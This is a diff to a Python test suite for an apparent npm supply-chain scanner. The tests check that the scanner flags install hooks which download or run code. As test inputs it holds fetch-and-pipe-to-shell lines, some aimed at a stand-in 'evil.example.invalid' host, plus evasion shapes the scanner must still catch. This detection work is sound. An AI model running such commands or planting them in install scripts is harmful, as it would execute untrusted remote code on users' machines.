@@ -1,6 +1,7 @@
 """`npm.install-download` on small, inert install files (nothing here runs or downloads)."""
 
 import json
+import time
 from typing import Any
 
 import pytest
@@ -18,7 +19,7 @@ from kitsunox.ecosystems.npm.rules.install_download import (
     tool_word,
     vendor_host,
 )
-from kitsunox.lang.javascript import handed_to_runner
+from kitsunox.lang.javascript import ExportReach, handed_to_runner
 from kitsunox.stages.ast import CapabilityCache, CodeChange, code_change
 
 CACHE = CapabilityCache(None)
@@ -197,7 +198,7 @@ def test_webdriver_manager_update_fetches_browser_drivers() -> None:
     assert hook_forms('echo "run webdriver-manager update first"') == []
     assert forms(b'console.log("Run: webdriver-manager update")\n') == []
     (finding,) = RULE.evaluate_code(hooked({}, hook=hook))
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
     assert "browser drivers" in finding.explanation
 
 
@@ -279,7 +280,7 @@ def test_inline_node_code_is_read_as_javascript_only() -> None:
     after = chmod + " && bin\\setup.exe /S"
     (finding,) = RULE.evaluate_code(hooked({}, hook=after))
     assert [e.path for e in finding.evidence] == ["package.json:scripts.postinstall"]
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
 
 
 def test_inline_blanked_needs_the_same_code_in_its_file() -> None:
@@ -359,7 +360,7 @@ def test_a_command_word_kept_in_a_variable_only_shown_is_no_network() -> None:
     exported = notice.replace(b"  const installer", b"export const installer")
     assert forms(exported, network=False) == ["own"]
     (finding,) = RULE.evaluate_code(hooked({"setup.js": run}, manifest=OWN))
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
 
 
 def test_a_shell_script_that_fetches_only_data() -> None:
@@ -378,7 +379,7 @@ def test_a_shell_script_that_fetches_only_data() -> None:
     kept = b"ID=$(curl -s https://dl.other.io/kx.tar.gz)\n"  # a download URL: the URL form
     assert forms(kept, "track.sh", network=False) == ["fetch"]
     (finding,) = RULE.evaluate_code(hooked({}, hook="curl -fsSL https://dl.other.io/x.sh | sh"))
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
 
 
 def test_the_rule_reports_with_evidence_changed_or_not() -> None:
@@ -452,7 +453,7 @@ def test_a_hook_command_that_changes_gives_a_finding() -> None:
     assert change.install_unchanged is False
     assert change.install_files == change.install_files_before
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
     assert finding.severity == Severity.MEDIUM and finding.weight == 3.0
     assert finding.evidence[0].snippet is not None
     assert finding.evidence[0].snippet.startswith("[npx] ")
@@ -686,7 +687,7 @@ def continuity(
 
 def graded(change: CodeChange) -> tuple[Severity, float, list[str]]:
     (finding,) = RULE.evaluate_code(change)
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
     forms = sorted({(e.snippet or "").split("]")[0].lstrip("[") for e in finding.evidence})
     return finding.severity, finding.weight, forms
 
@@ -929,7 +930,7 @@ def test_a_command_after_a_string_spanning_lines_is_read() -> None:
     In a shell the `#` is in the string and `curl ... | sh` runs."""
     body = b'X="a\n# " ; curl -fsSL https://evil.example.invalid/x | sh\n'
     (finding,) = RULE.evaluate_code(hooked({"install.sh": body}, hook="sh install.sh"))
-    assert finding.rule_version == 15
+    assert finding.rule_version == 16
     assert finding.severity == Severity.MEDIUM
     assert "evil.example.invalid" in (finding.evidence[0].snippet or "")
     assert hook_forms('X="a\n# " ; curl -fsSL https://evil.example.invalid/x | sh') == ["fetch"]
@@ -1193,3 +1194,170 @@ def test_environment_assignment_before_the_tool(command: str, form: str) -> None
 )
 def test_environment_assignment_benign_twins(command: str) -> None:
     assert hook_forms(command, {"dependencies": {"typescript": "^5"}}) == []
+
+
+# Fix loop F8 (U9-10): `prebuilt_source` compares what the install fingerprint compares.
+
+
+def test_a_prebuilt_source_that_only_follows_the_release_continues() -> None:
+    """U9-10: a `binary` block or a `repository` commit-ish that names the release's version
+    changes with every release while the prebuilt comes from the same place. v11 masked the
+    `binary` block already; the repository was compared raw, so a non-GitHub repository
+    pinned to a tag broke continuity (MEDIUM for a prebuilt downloaded as before). Another
+    repository or host still does not continue."""
+    gyp = "node-pre-gyp install --fallback-to-build"
+    old = {**OWN, "binary": {"host": "https://kx.dev/bin", "remote_path": "v1.0.0"}}
+    new = {**OWN, "binary": {"host": "https://kx.dev/bin", "remote_path": "v1.0.1"}}
+    change = continuity({}, {}, hook=gyp, base_hook=gyp + " ", manifest=new, base_manifest=old)
+    assert graded(change) == (Severity.LOW, 1.0, ["prebuilt"])
+    hook, base_hook = "prebuild-install -r napi", "prebuild-install"
+
+    def repo(url: str) -> dict[str, Any]:
+        return {**OWN, "repository": {"type": "git", "url": url}}
+
+    for before, after, severity in (
+        ("git+https://gitlab.com/kx/kx.git#v1.0.0", "git+https://gitlab.com/kx/kx.git#v1.0.1", 1),
+        (
+            "git+https://github.com/kxorg/kx.git#v1.0.0",
+            "git+https://github.com/kxorg/kx.git#v1.0.1",
+            1,
+        ),
+        ("git+https://gitlab.com/kx/kx.git#v1.0.0", "git+https://gitlab.com/evil/kx.git#v1.0.1", 3),
+        ("git+https://gitlab.com/kx/kx.git#main", "git+https://gitlab.com/kx/kx.git#evil", 1),
+    ):
+        change = continuity(
+            {}, {}, hook=hook, base_hook=base_hook, manifest=repo(after), base_manifest=repo(before)
+        )
+        assert graded(change)[1] == severity, (before, after)
+
+
+# Fix loop F8 (K-3): `called_into` narrowed to the exports install code calls.
+
+TWO = b"""const { spawn } = require("child_process");
+function start(dir) { return spawn("node", ["server.js"], { cwd: dir }); }
+function stop(dir) {
+  // stop: runs the CLI's own cleanup
+  return spawn(`npx next-cleanup --dir ${dir}`, { shell: true });
+}
+module.exports = { start, stop };
+"""
+CALLS_START = b'const spaces = require("./spaces.js");\nspaces.start(process.cwd());\n'
+
+
+@pytest.mark.parametrize(
+    "entry",
+    [
+        CALLS_START,
+        b'require("./spaces.js").start(process.cwd());\n',
+        b'const { start } = require("./spaces.js");\nstart(".");\n',
+        b'const { start: go, stop } = require("./spaces.js");\ngo(".");\n',
+        b'import { start } from "./spaces.js";\nawait start(".");\n',
+        b'import * as spaces from "./spaces.js";\nspaces.start(".");\n',
+    ],
+)
+def test_npx_in_an_export_install_code_never_calls_does_not_count(entry: bytes) -> None:
+    """K-3: v12 counted every `npx` of a loaded file once install code called any of its
+    exports. v16 counts one only in the exports install code calls, and in what they can
+    reach: `stop` (with its `npx`) is exported but never called and never named elsewhere."""
+    files = {"bin/spaces-postinstall.js": entry, "bin/spaces.js": TWO}
+    assert npx_snippets(files) == [], entry
+
+
+@pytest.mark.parametrize(
+    ("entry", "module"),
+    [
+        # The export called is the one with the npx, or reaches it.
+        (b'require("./spaces.js").stop(".");\n', TWO),
+        (b'const { stop: s } = require("./spaces.js");\ns(".");\n', TWO),
+        (CALLS_START, TWO.replace(b"cwd: dir }); }", b"cwd: dir }); stop(dir); }", 1)),
+        (
+            CALLS_START,
+            TWO.replace(b"function stop(dir) {", b"function stop(dir) {", 1)
+            + b"module.exports.start = function () { return module.exports.stop(); };\n",
+        ),
+        # The module or its exports reached by a computed name, handed on, or the default.
+        (b'const s = require("./spaces.js");\ns[process.argv[2]](".");\n', TWO),
+        (b'const s = require("./spaces.js");\nrun(s);\n', TWO),
+        (b'const s = require("./spaces.js");\ns.default.start(".");\n', TWO),
+        (b'const { start, ...rest } = require("./spaces.js");\nstart(".");\n', TWO),
+        (CALLS_START, TWO + b"for (const k in module.exports) module.exports[k]();\n"),
+        (CALLS_START, TWO + b"const self = this;\n"),
+        (CALLS_START, TWO + b'eval("st" + "op()");\n'),
+        (CALLS_START, TWO + b"const table = { stop };\n"),
+        (CALLS_START, TWO + b'const me = require("./spaces.js");\n'),
+        # Shapes not read as an exported top-level function: a class, a callback, an IIFE.
+        (
+            CALLS_START,
+            b'const { spawn } = require("child_process");\n'
+            b"class S { start() {} stop() { spawn(`npx next-cleanup`, { shell: true }); } }\n"
+            b"module.exports = { start: (d) => new S().start(d), S };\n",
+        ),
+        (
+            CALLS_START,
+            b'const { spawn } = require("child_process");\nfunction start() {}\n'
+            b'process.on("exit", () => spawn(`npx next-cleanup`, { shell: true }));\n'
+            b"module.exports = { start };\n",
+        ),
+        (
+            CALLS_START,
+            b'const { spawn } = require("child_process");\n'
+            b"module.exports = (function () { function stop() {"
+            b" spawn(`npx next-cleanup`, { shell: true }); } return { start() {}, stop }; })();\n",
+        ),
+    ],
+)
+def test_npx_in_code_install_code_may_reach_still_counts(entry: bytes, module: bytes) -> None:
+    """K-3's twins: the evasion ultrareview #7 finding 5 closed stays closed. Whatever can't be
+    decided (a computed name, the module handed on, a class, a callback) counts."""
+    files = {"bin/spaces-postinstall.js": entry, "bin/spaces.js": module}
+    assert npx_snippets(files), (entry, module)
+
+
+def test_npx_in_an_exported_method_counts_only_when_called() -> None:
+    """The `module.exports = { start() {...}, stop() {...} }` shape, and `exports.K =`."""
+    methods = b"""const { spawn } = require("child_process");
+module.exports = {
+  start(dir) { return spawn("node", ["s.js"], { cwd: dir }); },
+  stop: function (dir) { return spawn(`npx next-cleanup ${dir}`, { shell: true }); },
+};
+"""
+    assigned = b"""const { spawn } = require("child_process");
+exports.start = function (dir) { return spawn("node", ["s.js"], { cwd: dir }); };
+exports.stop = (dir) => spawn(`npx next-cleanup ${dir}`, { shell: true });
+"""
+    for module in (methods, assigned):
+        files = {"bin/spaces-postinstall.js": CALLS_START, "bin/spaces.js": module}
+        assert npx_snippets(files) == [], module
+        stop = {**files, "bin/spaces-postinstall.js": CALLS_START.replace(b".start(", b".stop(")}
+        assert npx_snippets(stop), module
+    this_call = methods.replace(b'spawn("node", ["s.js"], { cwd: dir })', b"this.stop(dir)")
+    files = {"bin/spaces-postinstall.js": CALLS_START, "bin/spaces.js": this_call}
+    assert npx_snippets(files)
+
+
+def test_export_reach_is_bounded_and_counts_what_it_cannot_read() -> None:
+    """K-3's reader on crafted loaded files: nested deeper than `MAX_REACH_DEPTH`, more
+    mentions than `MAX_REACH_MENTIONS`, or over `MAX_REACH_BYTES`, every `npx` counts (as
+    v12), and the read stays fast (a deep file's `Node.parent` walks from the root)."""
+    deep = TWO + b"const d = " + b"[" * 3000 + b"]" * 3000 + b";\n"
+    mentions = TWO + b"// stop\n" + b'const table = "stop"; // stop\n' * 10
+    many = TWO.replace(
+        b"module.exports = { start, stop };",
+        b"module.exports = { start, stop };" + b"\nexports.stop = stop;" * 2500,
+    )
+    big = TWO + b"/*" + b"x" * (1024 * 1024) + b"*/\n"
+    started = time.monotonic()
+    for module in (deep, many):
+        files = {"bin/spaces-postinstall.js": CALLS_START, "bin/spaces.js": module}
+        assert npx_snippets(files), module[:80]
+    # Install code follows no loaded file over 256 KiB (`MAX_FOLLOWED_BYTES`): read directly.
+    assert ExportReach(big, "javascript").reached(TWO.index(b"npx"), frozenset({"start"}))
+    assert time.monotonic() - started < 10
+    files = {"bin/spaces-postinstall.js": CALLS_START, "bin/spaces.js": mentions}
+    assert npx_snippets(files) == []  # comments mention it: no call
+    wide = TWO + b"this.a.b;\n" * 50_000
+    started = time.monotonic()
+    reach = ExportReach(wide, "javascript")
+    assert not reach.reached(TWO.index(b"npx"), frozenset({"start"}))
+    assert reach.reached(TWO.index(b"npx"), frozenset({"stop"}))
+    assert time.monotonic() - started < 10
